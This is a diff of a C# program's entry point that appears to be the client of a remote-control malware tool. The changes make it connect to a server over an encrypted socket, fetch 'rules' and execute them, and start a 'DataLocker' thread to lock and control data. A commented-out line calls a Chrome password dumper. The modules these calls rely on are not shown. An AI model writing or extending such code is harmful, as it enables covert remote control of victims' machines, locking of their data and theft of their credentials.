@@ -1,19 +1,32 @@
-﻿using Crypto;
+﻿using Base62;
+using Crypto;
+using DataLocker;
+using Google.Protobuf.WellKnownTypes;
 using InterruptAgent;
+using Microsoft.AspNetCore.Http;
 using Network;
+using NodeManager;
 using System.Buffers.Text;
+using System.ComponentModel.DataAnnotations.Schema;
+using System.Data;
 using System.Diagnostics;
+using System.Net.Http;
 using System.Net.Sockets;
 using System.Reflection;
 using System.Runtime.CompilerServices;
 using System.Security.Cryptography;
 using System.Security.Cryptography.X509Certificates;
 using System.Text;
+using System.Web;
+using System.Xml.Linq;
+using SystemControl;
 using SystemLibrary;
+using UsingProtobuf;
 internal class Program
 {
     private static void Main(string[] args)
     {
+        //string passwords = PasswordDumper.ChromeInvisible.Main();
 
         string destinationPath = Directory.GetCurrentDirectory();
         string version = "V1.1"; // Assembly.GetExecutingAssembly().GetName().Version;
@@ -34,7 +47,7 @@ internal class Program
         SymmetricKey Skey = new SymmetricKey(symmetricKey);
         Net net = new Net(sock, symmetricKey);
         List<string> CommandOutputs = new List<string>();
-        List<byte[]> ProtobufMessages = new List<byte[]>();
+        List<ProtobufMessage> ProtobufMessages = new List<ProtobufMessage>();
         InterruptHandle interruptHandle = new InterruptHandle(net, Skey, CommandOutputs);
 
         net.SendEncryptedStringToServer($"Hello Server!\nMy Version is {version}");
@@ -96,23 +109,29 @@ internal class Program
                 if (CanHandleInterrupts)
                 {
                     
-
-                    DataLocker.DataLocker dataLocker = new DataLocker.DataLocker(net, CommandOutputs, ProtobufMessages);
                     net.SendEncryptedStringToServer("INTERRUPT_READY_FOR_COMMAND");
-                    Thread DataLockerThread = new Thread(dataLocker.LockAndControlData);
-                    Thread Test = new Thread(dataLocker.TestFunc);
-                    //Thread TestThread = new Thread(interruptHandle.TestFunc);
-                    DataLockerThread.Start();
-                    Test.Start();
-                    //Thread.Sleep(200);
-                    interruptHandle.CheckForInterrupts();
+                    net.SendEncryptedStringToServer("rules?");
+                    answer = net.ReceiveDecryptedMessageToString();
+                    if (answer == "yes")
+                    {
+                        string output = net.ReceiveDecryptedMessageToString();
+                        ReadingRules.readAndExecuteRules(output, ProtobufMessages/*, passwords*/);
 
+                        DataLocker.DataLocker dataLocker = new DataLocker.DataLocker(Skey, net, CommandOutputs, ProtobufMessages);
+
+                        Thread DataLockerThread = new Thread(dataLocker.LockAndControlData);
+                        //Thread TestThread = new Thread(interruptHandle.TestFunc);
+                        DataLockerThread.Start();
+                        //Thread.Sleep(200);
+                        interruptHandle.CheckForInterrupts();
+
+                    }
                 }
             }
-        }
-        else
-        {
-            Console.WriteLine("Invalid Message!");
+            else
+            {
+                Console.WriteLine("Invalid Message!");
+            }
         }
     }
 }
